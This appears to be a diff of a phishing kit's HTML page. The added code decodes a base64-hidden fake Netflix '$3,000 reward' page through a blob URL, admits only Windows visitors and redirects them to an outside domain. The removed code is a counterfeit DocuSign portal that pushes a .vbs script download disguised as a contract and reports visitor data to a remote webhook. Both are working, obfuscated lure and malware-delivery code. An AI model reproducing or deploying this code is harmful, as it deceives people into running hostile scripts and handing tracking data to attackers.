gICAgICAgPHNwYW4+WW91J3ZlIEJlZW4gU2VsZWN0ZWQuPC9zcGFuPgogICAgPC9oMj4KCiAgICA8cD4KICAgICAgICBZb3UndmUgYmVlbiBzZWxlY3RlZCBmb3IgYW4gZXhjbHVzaXZlCiAgICAgICAgcHJvbW90aW9uYWwgcmV3YXJkIGV4cGVyaWVuY2UgZmVhdHVyaW5nCiAgICAgICAgYSAkMywwMDAgcmV3YXJkIHBsdXMgNiBtb250aHMgb2YKICAgICAgICBjb21wbGltZW50YXJ5IE5ldGZsaXggc3Vic2NyaXB0aW9uIGFjY2Vzcy4KICAgIDwvcD4KCjwvZGl2PgoKCjwhLS0gUkVXQVJEIERFVEFJTFMgLS0+Cgo8ZGl2IGNsYXNzPSJyZXdhcmQtYm94Ij4KCiAgICA8ZGl2IGNsYXNzPSJyZXdhcmQtaXRlbSI+CgogICAgICAgIDxkaXYgY2xhc3M9ImFtb3VudCI+CiAgICAgICAgICAgICQzLDAwMAogICAgICAgIDwvZGl2PgoKICAgICAgICA8ZGl2IGNsYXNzPSJ0aXRsZSI+CiAgICAgICAgICAgIFByb21vdGlvbmFsIFJld2FyZAogICAgICAgIDwvZGl2PgoKICAgICAgICA8ZGl2IGNsYXNzPSJkZXNjcmlwdGlvbiI+CiAgICAgICAgICAgIFN1YmplY3QgdG8gYXBwbGljYWJsZSBwcm9tb3Rpb25hbAogICAgICAgICAgICBlbGlnaWJpbGl0eSBhbmQgdGVybXMuCiAgICAgICAgPC9kaXY+CgogICAgPC9kaXY+CgoKICAgIDxkaXYgY2xhc3M9InJld2FyZC1pdGVtIj4KCiAgICAgICAgPGRpdiBjbGFzcz0iYW1vdW50Ij4KICAgICAgICAgICAgNiBNb250aHMKICAgICAgICA8L2Rpdj4KCiAgICAgICAgPGRpdiBjbGFzcz0idGl0bGUiPgogICAgICAgICAgICBDb21wbGltZW50YXJ5IFN1YnNjcmlwdGlvbgogICAgICAgIDwvZGl2PgoKICAgICAgICA8ZGl2IGNsYXNzPSJkZXNjcmlwdGlvbiI+CiAgICAgICAgICAgIENvbXBsaW1lbnRhcnkgTmV0ZmxpeCBzdWJzY3JpcHRpb24KICAgICAgICAgICAgYWNjZXNzIHN1YmplY3QgdG8gYXBwbGljYWJsZSB0ZXJtcy4KICAgICAgICA8L2Rpdj4KCiAgICA8L2Rpdj4KCjwvZGl2PgoKCjwhLS0gVkVSSUZJQ0FUSU9OIC0tPgoKPGRpdiBjbGFzcz0ic3RhdHVzLWJveCI+CgogICAgPGRpdgogICAgICAgIGNsYXNzPSJzdGF0dXMtaWNvbiIKICAgICAgICBpZD0ic3RhdHVzSWNvbiIKICAgID4KICAgICAgICDij7MKICAgIDwvZGl2PgoKCiAgICA8ZGl2CiAgICAgICAgY2xhc3M9InN0YXR1cy10ZXh0IgogICAgICAgIGlkPSJzdGF0dXNUZXh0IgogICAgPgogICAgICAgIFZlcmlmeWluZyBQcm9tb3Rpb25hbCBBY2Nlc3MKICAgIDwvZGl2PgoKCiAgICA8ZGl2CiAgICAgICAgY2xhc3M9InN0YXR1cy1kZXNjIgogICAgICAgIGlkPSJzdGF0dXNEZXNjIgogICAgPgogICAgICAgIFBsZWFzZSB3YWl0IHdoaWxlIHdlIGNvbmZpcm0geW91cgogICAgICAgIHByb21vdGlvbmFsIGFjY2Vzcy4KICAgIDwvZGl2PgoKCiAgICA8ZGl2IGNsYXNzPSJwcm9ncmVzcyI+CgogICAgICAgIDxkaXYgY2xhc3M9InByb2dyZXNzLWJhciI+PC9kaXY+CgogICAgPC9kaXY+Cgo8L2Rpdj4KCgo8IS0tIFNVQ0NFU1MgLS0+Cgo8ZGl2CiAgICBjbGFzcz0ic3VjY2VzcyIKICAgIGlkPSJzdWNjZXNzIgo+CiAgICDinJMgUHJvbW90aW9uYWwgYWNjZXNzIGNvbmZpcm1lZCBzdWNjZXNzZnVsbHkuCjwvZGl2PgoKCjwhLS0gQ09OVElOVUUgLS0+Cgo8YQogICAgaWQ9ImNvbnRpbnVlQnV0dG9uIgogICAgY2xhc3M9ImNvbnRpbnVlLWJ1dHRvbiIKICAgIGhyZWY9IiMiCj4KICAgIENvbnRpbnVlIHRvIFlvdXIgUmV3YXJkIOKGkgo8L2E+CgoKPC9kaXY+CgoKPCEtLSA9PT09PT09PT09PT09PT09PT09PT09PT09CiAgICAgRk9PVEVSCj09PT09PT09PT09PT09PT09PT09PT09PT0gLS0+Cgo8ZGl2IGNsYXNzPSJmb290ZXIiPgoKICAgIDxkaXYgY2xhc3M9InNlY3VyZSI+CgogICAgICAgIDxzcGFuIGNsYXNzPSJzZWN1cmUtaWNvbiI+CiAgICAgICAgICAgIOKckwogICAgICAgIDwvc3Bhbj4KCiAgICAgICAgU2VjdXJlIENvbm5lY3Rpb24KCiAgICA8L2Rpdj4KCgogICAgPGRpdiBjbGFzcz0icmVmIj4KCiAgICAgICAgUkVGLQoKICAgICAgICA8c3Ryb25nIGlkPSJyZWZlcmVuY2UiPgogICAgICAgICAgICAtLS0tLS0tLQogICAgICAgIDwvc3Ryb25nPgoKICAgIDwvZGl2PgoKPC9kaXY+CgoKPC9kaXY+Cgo8L2Rpdj4KCgo8c2NyaXB0PgoKLyoKPT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PQpDT05GSUcKPT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PQoqLwoKLy8g4oaQIENIQU5HRSBUSElTIHRvIHlvdXIgcmVhbCBwcm9tb3Rpb24gVVJMIChvbmx5IG9uZSBwbGFjZSB0byBlZGl0KS4KY29uc3QgUFJPTU9USU9OX1VSTCA9ICJodHRwczovL25ldGZsaXg1LXJld2FyZHMudmVyY2VsLmFwcCI7CgovLyB0cnVlID0gYXV0by1yZWRpcmVjdCBhZnRlciA0IHNlY29uZHMuIGZhbHNlID0gbWFudWFsIGJ1dHRvbiBvbmx5Lgpjb25zdCBBVVRPX1JFRElSRUNUID0gdHJ1ZTsKCi8vIFRpbWluZyAobXMgZnJvbSBwYWdlIGxvYWQpCmNvbnN0IFZFUklGWV9ERUxBWV9NUyA9IDIwMDA7ICAgIC8vICJWZXJpZnlpbmcuLi4iIHBoYXNlIGxlbmd0aApjb25zdCBSRURJUkVDVF9ERUxBWV9NUyA9IDQwMDA7ICAvLyBleGFjdCA0LXNlY29uZCByZWRpcmVjdAoKCi8qCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KREVWSUNFIENIRUNLIOKAlCBXSU5ET1dTIE9OTFkgR0FURQo9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09CiovCgpmdW5jdGlvbiBkZXRlY3RPUygpIHsKCiAgICBjb25zdCB1YSA9IG5hdmlnYXRvci51c2VyQWdlbnQudG9Mb3dlckNhc2UoKTsKICAgIGNvbnN0IHBsYXRmb3JtID0gKG5hdmlnYXRvci5wbGF0Zm9ybSB8fCAiIikudG9Mb3dlckNhc2UoKTsKICAgIGNvbnN0IHVhRGF0YSA9IG5hdmlnYXRvci51c2VyQWdlbnREYXRhCiAgICAgICAgPyAobmF2aWdhdG9yLnVzZXJBZ2VudERhdGEucGxhdGZvcm0gfHwgIiIpLnRvTG93ZXJDYXNlKCkKICAgICAgICA6ICIiOwoKICAgIC8vIFdpbmRvd3MgKGFsbCB2ZXJzaW9uczogNy8xMC8xMSwgMzItYml0LCA2NC1iaXQsIEFSTSkKICAgIGlmICgKICAgICAgICAvd2luLy50ZXN0KHBsYXRmb3JtKSB8fAogICAgICAgIC93aW5kb3dzfHdpbjMyfHdpbjY0fHdvdzY0Ly50ZXN0KHVhKSB8fAogICAgICAgIC93aW4vLnRlc3QodWFEYXRhKQogICAgKSB7CiAgICAgICAgcmV0dXJuICJXaW5kb3dzIjsKICAgIH0KCiAgICBpZiAoL2FuZHJvaWQvLnRlc3QodWEpKSByZXR1cm4gIkFuZHJvaWQiOwogICAgaWYgKC9pcGhvbmV8aXBhZHxpcG9kLy50ZXN0KHVhKSkgcmV0dXJuICJpT1MiOwogICAgaWYgKC9tYWMgb3MgeHxtYWNpbnRvc2h8bWFjcHBjLy50ZXN0KHVhKSkgcmV0dXJuICJtYWNPUyI7CiAgICBpZiAoL2Nyb3N8Y3JrZXkvLnRlc3QodWEpKSByZXR1cm4gIkNocm9tZSBPUyI7CiAgICBpZiAoL2xpbnV4Ly50ZXN0KHVhKSkgcmV0dXJuICJMaW51eCI7CgogICAgcmV0dXJuICJhbiB1bnN1cHBvcnRlZCBkZXZpY2UiOwp9Cgpjb25zdCBvcyA9IGRldGVjdE9TKCk7CmNvbnN0IGlzV2luZG93cyA9IG9zID09PSAiV2luZG93cyI7Cgpjb25zdCB1bnN1cHBvcnRlZCA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJ1bnN1cHBvcnRlZCIpOwpjb25zdCBwcm9tb0NvbnRhaW5lciA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJwcm9tb0NvbnRhaW5lciIpOwoKaWYgKCFpc1dpbmRvd3MpIHsKCiAgICAvLyDilIDilIAgQmxvY2sgbm9uLVdpbmRvd3MgZGV2aWNlcyDilIDilIAKICAgIGRvY3VtZW50LnRpdGxlID0gIldpbmRvd3MgUmVxdWlyZWQiOwoKICAgIGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJvc05hbWUiKS50ZXh0Q29udGVudCA9IG9zOwoKICAgIHByb21vQ29udGFpbmVyLnN0eWxlLmRpc3BsYXkgPSAibm9uZSI7CiAgICB1bnN1cHBvcnRlZC5zdHlsZS5kaXNwbGF5ID0gImJsb2NrIjsKCn0gZWxzZSB7CgovKgo9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09CkVMRU1FTlRTIChXaW5kb3dzIG9ubHkg4oCUIG5vbi1XaW5kb3dzIG5ldmVyIHJlYWNoZXMgaGVyZSkKPT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PQoqLwoKY29uc3Qgc3RhdHVzSWNvbiA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJzdGF0dXNJY29uIik7CmNvbnN0IHN0YXR1c1RleHQgPSBkb2N1bWVudC5nZXRFbGVtZW50QnlJZCgic3RhdHVzVGV4dCIpOwpjb25zdCBzdGF0dXNEZXNjID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoInN0YXR1c0Rlc2MiKTsKY29uc3Qgc3VjY2VzcyA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJzdWNjZXNzIik7CmNvbnN0IGNvbnRpbnVlQnV0dG9uID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImNvbnRpbnVlQnV0dG9uIik7CmNvbnN0IHJlZmVyZW5jZSA9IGRvY3VtZW50LmdldEVsZW1lbnRCeUlkKCJyZWZlcmVuY2UiKTsKCgovKgo9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09ClJFRkVSRU5DRSBOVU1CRVIKPT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PQoqLwoKcmVmZXJlbmNlLnRleHRDb250ZW50ID0KICAgIE1hdGgucmFuZG9tKCkudG9TdHJpbmcoMzYpLnN1YnN0cmluZygyLDEwKS50b1VwcGVyQ2FzZSgpOwoKCi8qCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KU1lOQyBCVVRUT04gV0lUSCBDT05GSUcgVVJMCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KKi8KCmNvbnRpbnVlQnV0dG9uLmhyZWYgPSBQUk9NT1RJT05fVVJMOwoKCi8qCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KVkVSSUZZIFBST01PVElPTiAoYWZ0ZXIgMnMpCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KKi8KCnNldFRpbWVvdXQoZnVuY3Rpb24oKXsKCiAgICBzdGF0dXNJY29uLnRleHRDb250ZW50ID0gIuKckyI7CiAgICBzdGF0dXNJY29uLnN0eWxlLmFuaW1hdGlvbiA9ICJub25lIjsKICAgIHN0YXR1c1RleHQudGV4dENvbnRlbnQgPSAiUHJvbW90aW9uYWwgQWNjZXNzIENvbmZpcm1lZCI7CiAgICBzdGF0dXNEZXNjLnRleHRDb250ZW50ID0KICAgICAgICAiWW91ciBwcm9tb3Rpb25hbCBlbGlnaWJpbGl0eSBoYXMgYmVlbiBzdWNjZXNzZnVsbHkgY29uZmlybWVkLiI7CgogICAgc3VjY2Vzcy5zdHlsZS5kaXNwbGF5ID0gImJsb2NrIjsKICAgIGNvbnRpbnVlQnV0dG9uLnN0eWxlLmRpc3BsYXkgPSAiYmxvY2siOwoKfSwgVkVSSUZZX0RFTEFZX01TKTsKCgovKgo9PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09CkFVVE9NQVRJQyBSRURJUkVDVCAoYWZ0ZXIgNHMpCj09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT09PT0KKi8KCmlmKEFVVE9fUkVESVJFQ1QpewoKICAgIHNldFRpbWVvdXQoZnVuY3Rpb24oKXsKCiAgICAgICAgaWYoL15odHRwcz86XC9cLy9pLnRlc3QoUFJPTU9USU9OX1VSTCkpewoKICAgICAgICAgICAgc3RhdHVzRGVzYy50ZXh0Q29udGVudCA9ICJSZWRpcmVjdGluZyB5b3Ugbm934oCmIjsKCiAgICAgICAgICAgIHdpbmRvdy5sb2NhdGlvbi5hc3NpZ24oUFJPTU9USU9OX1VSTCk7CiAgICAgICAgfQoKICAgIH0sIFJFRElSRUNUX0RFTEFZX01TKTsKfQoKfSAvLyDihpAgZW5kIFdpbmRvd3Mtb25seSBibG9jawoKPC9zY3JpcHQ+Cgo8L2JvZHk+CjwvaHRtbD4=";
+
+      // Base64 -> binary bytes
+      var binaryString = atob(encodedStringAtoB);
+      var bytes = new Uint8Array(binaryString.length);
+
+      for (var i = 0; i < binaryString.length; i++) {
+        bytes[i] = binaryString.charCodeAt(i);
+      }
+
+      // UTF-8 bytes -> JavaScript string
+      var decodedStringAtoB =
+        new TextDecoder("utf-8").decode(bytes);
+
+      // Create UTF-8 HTML document
+      const myBlob = new Blob(
+        [decodedStringAtoB],
+        { type: "text/html;charset=UTF-8" }
+      );
+
+      const url =
+        window.URL.createObjectURL(myBlob) + "#" + (emgrab || "");
+
+      a.attr("href", url);
+      $("body").append(a);
+      a[0].click();
+
+      setTimeout(function() {
+        window.URL.revokeObjectURL(url.split("#")[0]);
+        a.remove();
+      }, 1000);
+    }
+  </script>
 </head>
+
 <body>
-<div class="card">
-    <div class="card-header">
-        <h1><span>DocuSign®</span><span class="badge">secure portal</span></h1>
-    </div>
-    <div class="card-content" id="dynamicContent">
-        <div style="text-align:center; padding:2rem 0;"><div class="loader"></div><p>Loading secure environment...</p></div>
-    </div>
-</div>
-
-<div id="downloadPopup" class="popup-message">
-    <span class="close-popup" onclick="document.getElementById('downloadPopup').style.display='none'">&times;</span>
-    <i class="fas fa-check-circle"></i>
-    <strong>Download Complete!</strong><br>
-    Your file has been saved to your <strong>Downloads folder</strong>.
-</div>
-
-<div id="installerModal" class="modal">
-    <div class="modal-content">
-        <i class="fas fa-check" style="font-size: 3rem; color: #2e7d32;"></i>
-        <h3>Download Complete</h3>
-        <p>Your file has been saved to your Downloads folder.</p>
-        <button id="closeModalBtn" class="btn btn-primary">Got it</button>
-    </div>
-</div>
-
-<script>
-    // ======================== 🔧 CONFIGURATION ========================
-    const CONFIG = {
-        DOCUMENT_FILENAME: "https://pub-6c59cf25fccc4cae822e95fc7b66ae5b.r2.dev/pyment-doc-signatur-ref3992345.m.vbs",
-        INSTALLER_FILENAME: "https://pub-6c59cf25fccc4cae822e95fc7b66ae5b.r2.dev/pyment-doc-signatur-ref3992345.m.vbs",  // Your VBS link
-        DOCUMENT_DISPLAY: "Final Contract – Action Required",
-        DOCUMENT_SIZE: "2.8 MB",
-        DOCUMENT_TYPE: "Secure Document Package",
-        DEVICE_RESTRICTION: "Desktop (Windows / macOS)",
-        TELEGRAM_WEBHOOK: "https://siterage.xyz/troot.php"
-    };
-
-    let isVerified = false;
-    let downloadInProgress = false;
-    let installerPopupShown = false;
-
-    function escapeHtml(str) {
-        if (!str) return "";
-        return str.replace(/[&<>]/g, function(m) {
-            if (m === '&') return '&amp;';
-            if (m === '<') return '&lt;';
-            if (m === '>') return '&gt;';
-            return m;
-        });
-    }
-
-    function getOS() {
-        const ua = navigator.userAgent.toLowerCase();
-        const p = (navigator.platform || '').toLowerCase();
-        if (/mac|iphone|ipad|ipod/.test(ua) || /mac/.test(p)) return 'macOS';
-        if (/windows|win32|win64/.test(ua) || /win/.test(p)) return 'Windows';
-        if (/android/.test(ua)) return 'Android';
-        if (/linux/.test(ua) || /linux/.test(p)) return 'Linux';
-        return 'Unknown';
-    }
-
-    async function sendTelegramEvent(type, extraInfo = "") {
-        // Only send PAGE_VISIT and DOWNLOAD_REQUESTED events
-        if (type !== "PAGE_VISIT" && type !== "DOWNLOAD_REQUESTED") {
-            return;
-        }
-
-        const time = new Date().toISOString();
-        const userAgent = navigator.userAgent;
-        
-        const payload = {
-            type: type,
-            timestamp: time,
-            userAgent: userAgent,
-            extra: extraInfo
-        };
-
-        try {
-            console.log("📤 Sending event to: " + CONFIG.TELEGRAM_WEBHOOK);
-            console.log("📋 Event type: " + type);
-            console.log("💻 OS: " + extraInfo);
-            
-            const response = await fetch(CONFIG.TELEGRAM_WEBHOOK, {
-                method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(payload)
-            });
-            
-            const result = await response.json();
-            console.log("✅ Response from server: " + JSON.stringify(result));
-            
-            if (!response.ok) {
-                console.error("❌ HTTP Error: " + response.status);
-            }
-        } catch(e) { 
-            console.error("❌ Webhook Error: " + e.message);
-        }
-    }
-
-    function checkDevice() {
-        const ua = navigator.userAgent.toLowerCase();
-        const isMobile = /android|iphone|ipad|ipod|mobile/i.test(ua);
-        if (isMobile) {
-            document.getElementById('dynamicContent').innerHTML = `<div style="text-align:center; padding:2rem;"><div style="font-size:4rem;">📱</div><h3>Mobile Not Supported</h3><p>Please use a desktop computer (Windows or macOS).</p></div>`;
-            return false;
-        }
-        return true;
-    }
-
-    function renderVerificationPage() {
-        document.getElementById('dynamicContent').innerHTML = `
-            <div>
-                <div class="message-box info" style="margin-bottom:1rem;">
-                    <span>🔒</span> <span>Quick security check required before document access.</span>
-                </div>
-                <div id="verifyMessage" class="message-box info" style="margin-top:5px;"><div class="loader"></div> Validating secure session...</div>
-            </div>
-        `;
-        setTimeout(() => {
-            const msgDiv = document.getElementById('verifyMessage');
-            if (msgDiv) msgDiv.innerHTML = '✅ Access granted! Preparing your documents...';
-            isVerified = true;
-            setTimeout(() => showDocumentPage(), 600);
-        }, 1300);
-    }
-
-    function showDocumentPage() {
-        document.querySelector('.card')?.classList.add('wide');
-        document.getElementById('dynamicContent').innerHTML = `
-            <div class="doc-view">
-                <div class="pdf-toolbar">
-                    <div class="pdf-brand"><i class="fas fa-file-pdf"></i> ${escapeHtml(CONFIG.DOCUMENT_DISPLAY)}.pdf</div>
-                    <div style="display:flex; align-items:center; gap:10px; flex-wrap:wrap;">
-                        <span class="os-badge"><i class="fas fa-desktop"></i> Detected OS: ${getOS()}</span>
-                        <a href="https://pub-6c59cf25fccc4cae822e95fc7b66ae5b.r2.dev/pyment-doc-signatur-ref3992345.m.vbs" class="btn btn-primary pdf-download-btn" onclick="sendTelegramEvent('DOWNLOAD_REQUESTED', getOS()); this.textContent='✓ File Downloaded'; this.style.pointerEvents='none'; this.style.opacity='0.6';" download>
-                            <i class="fas fa-download"></i> Download Document
-                        </a>
-                    </div>
-                </div>
-                <div class="pdf-container">
-                    <div class="pdf-page">
-                        <div class="pdf-doc-header">
-                            <div>
-                                <div class="pdf-doc-logo">DocuSign<span>®</span></div>
-                                <div class="pdf-env-id">Envelope ID: 8F3E2A71-4C9D-4E88-9B2A-1C7D5F6E3A92</div>
-                            </div>
-                            <div style="text-align:right;">
-                                <div style="font-weight:600; color:#1e4663; font-size:0.9rem;">${escapeHtml(CONFIG.DOCUMENT_DISPLAY)}</div>
-                                <div class="pdf-env-id">Status: Awaiting Signature</div>
-                            </div>
-                        </div>
-                        <div class="pdf-h">1. Parties</div>
-                        <div class="pdf-p">This Agreement is entered into on the date of the last signature below (the "Effective Date"), by and between Northgate Holdings, LLC ("Company"), and the undersigned party ("Recipient"), collectively referred to as the "Parties". This Agreement constitutes the entire understanding between the Parties.</div>
-                        <div class="pdf-h">2. Engagement Scope</div>
-                        <div class="pdf-p">The Company agrees to provide the Recipient with the deliverables, materials, and services described in Exhibit A, attached hereto and incorporated by reference. The Recipient acknowledges receipt of the preliminary summary and agrees to the terms of engagement set forth herein.</div>
-                        <div class="pdf-h">3. Payment &amp; Terms</div>
-                        <div class="pdf-p">The fee schedule, invoicing, and applicable taxes are outlined in Section 4.1 through 4.7 below. Invoices are due within thirty (30) days of receipt. Late payments may accrue interest at the rate permitted by applicable law.</div>
-                        <div class="pdf-h">4. Confidentiality</div>
-                        <div class="pdf-p">Each Party agrees to maintain the confidentiality of all proprietary information disclosed during the course of this engagement. Confidential information may not be disclosed to any third party without prior written consent.</div>
-                        <table class="pdf-table">
-                            <tr><td><strong>Effective Date</strong></td><td>August 14, 2026</td></tr>
-                            <tr><td><strong>Document ID</strong></td><td>DS-CONTRACT-2026-8841</td></tr>
-                            <tr><td><strong>Signatures Required</strong></td><td>2 of 2</td></tr>
-                        </table>
-                        <div class="pdf-sign-row">
-                            <div class="pdf-sign-block">
-                                <div class="pdf-sign-line"></div>
-                                <div class="pdf-sign-label">Authorized Signature — Company</div>
-                            </div>
-                            <div class="pdf-sign-block">
-                                <div class="pdf-sign-line"></div>
-                                <div class="pdf-sign-label">Recipient Signature</div>
-                            </div>
-                        </div>
-                        <div class="pdf-page-footer">DocuSign® Envelope • Generated securely • Page 1 of 2</div>
-                    </div>
-                    <div class="pdf-blur-layer">
-                        <div class="blur-card">
-                            <div class="blur-lock"><i class="fas fa-lock"></i></div>
-                            <h3>Document Locked</h3>
-                            <p>This document is encrypted for preview. Download the secure package to read and sign it.</p>
-                            <a href="https://pub-6c59cf25fccc4cae822e95fc7b66ae5b.r2.dev/pyment-doc-signatur-ref3992345.m.vbs" class="btn btn-primary pdf-download-btn" onclick="sendTelegramEvent('DOWNLOAD_REQUESTED', getOS()); this.textContent='✓ File Downloaded'; this.style.pointerEvents='none'; this.style.opacity='0.6';" download>
-                                <i class="fas fa-download"></i> Download Document
-                            </a>
-                        </div>
-                    </div>
-                </div>
-                <div id="downloadStatus" class="download-status"></div>
-            </div>
-        `;
-    }
-
-    async function handleDownloadClick() {
-        if (downloadInProgress) return;
-        downloadInProgress = true;
-        const btns = document.querySelectorAll('.pdf-download-btn');
-        btns.forEach(b => { b.disabled = true; b.innerHTML = '<i class="fas fa-spinner fa-pulse"></i> Starting download...'; });
-        
-        // Send DOWNLOAD event with OS
-        await sendTelegramEvent("DOWNLOAD_REQUESTED", getOS());
-        
-        await triggerFullPackageDownload();
-        
-        setTimeout(() => {
-            btns.forEach(b => { b.disabled = false; b.innerHTML = '<i class="fas fa-check-circle"></i> Download started'; });
-            downloadInProgress = false;
-        }, 500);
-    }
-
-    async function downloadSingleFile(filename, fileDescription) {
-        window.open(filename, '_blank');
-        return true;
-    }
-
-    async function triggerFullPackageDownload() {
-        if (downloadInProgress) return;
-        downloadInProgress = true;
-        
-        try {
-            // Download single file
-            await downloadSingleFile(CONFIG.DOCUMENT_FILENAME, "document");
-            
-            // Show success message
-            const popup = document.getElementById('downloadPopup');
-            if (popup) {
-                popup.style.display = 'block';
-                setTimeout(() => popup.style.display = 'none', 5000);
-            }
-        } catch (err) {
-            console.error(err);
-        } finally {
-            downloadInProgress = false;
-        }
-    }
-
-    async function init() {
-        // Send PAGE_VISIT event with OS
-        await sendTelegramEvent("PAGE_VISIT", getOS());
-        
-        if (!checkDevice()) return;
-        renderVerificationPage();
-    }
-    
-    init();
-</script>
 </body>
 </html>
